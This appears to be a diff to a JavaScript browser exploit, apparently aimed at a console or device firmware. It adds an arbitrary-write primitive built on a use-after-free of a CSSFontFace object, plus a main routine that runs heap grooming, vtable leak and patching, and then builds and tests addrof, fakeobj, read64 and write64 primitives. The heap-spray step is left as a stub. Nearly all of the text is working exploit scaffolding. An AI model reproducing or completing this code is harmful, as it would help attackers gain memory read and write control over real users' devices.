@@ -143,4 +143,77 @@ class ExploitEngine {
       return val;
     }
 
-    function write64(addr
+    function write64(addr, val) {
+      if (typeof addr !== "bigint" || typeof val !== "bigint") {
+        throw new Error("write64 requires addr and val as BigInt");
+      }
+      setUafField(m_clients, addr);
+      fake_view.setBigUint64(0, val, true);
+      if (DEBUG) console.log(`[Primitive] write64(0x${addr.toString(16)}, 0x${val.toString(16)})`);
+    }
+
+    this.primitives = { addrof, fakeobj, read64, write64 };
+    return this.primitives;
+  }
+}
+
+/**
+ * Main orchestration function to run the exploit steps in strict order.
+ * @param {DataView} uaf_view - DataView for the reclaimed CSSFontFace ArrayBuffer.
+ * @param {FontFace} uaf_font - The UAF CSSFontFace object.
+ * @param {ArrayBuffer} fake_ab - ArrayBuffer for fake object primitives.
+ * @param {DataView} fake_view - DataView of fake_ab for AAR/AAW.
+ * @param {Object} someBuffer - Known JS object with .addr BigInt property for leak.
+ * @param {bigint} firmwareVtableOffset - Static offset from base to vtable for firmware.
+ * @param {boolean} DEBUG - Enable debug logging.
+ */
+async function main(uaf_view, uaf_font, fake_ab, fake_view, someBuffer, firmwareVtableOffset, DEBUG = false) {
+  // Step 1: Setup UAF and heap grooming
+  function setupUAF() {
+    // TODO: Implement CSSFontFace re-entrancy and heap spray logic here
+    if (DEBUG) console.log("[Setup] UAF and heap spray setup started.");
+  }
+  setupUAF();
+
+  // Step 2: Instantiate ExploitEngine
+  function initEngine() {
+    if (DEBUG) console.log(`[Init] Initializing ExploitEngine for firmware ${CONFIG.TARGET_FIRMWARE_VERSION}`);
+    return new ExploitEngine(uaf_view, uaf_font, fake_ab, fake_view, DEBUG);
+  }
+  const engine = initEngine();
+
+  // Step 3: Execute full exploit chain
+  function execute() {
+    engine.heapGrooming();
+
+    const vtable = engine.leakAndCalculateVtable(someBuffer, firmwareVtableOffset);
+    engine.patchVtable(vtable);
+
+    engine.stabilizeStatus();
+
+    const primitives = engine.createPrimitives();
+
+    return primitives;
+  }
+
+  const primitives = execute();
+
+  // Step 4: Validate primitives
+  function verify() {
+    try {
+      // Attempt a safe read64 on someBuffer's address to verify primitive functionality
+      const testAddr = primitives.addrof(someBuffer);
+      const val = primitives.read64(testAddr);
+      if (DEBUG) console.log(`[Verify] read64 at 0x${testAddr.toString(16)} returned 0x${val.toString(16)}`);
+      console.log("[SUCCESS] Primitive validation succeeded.");
+      return true;
+    } catch (e) {
+      console.error("[ERROR] Primitive validation failed:", e);
+      return false;
+    }
+  }
+
+  verify();
+
+  return { engine, primitives };
+}
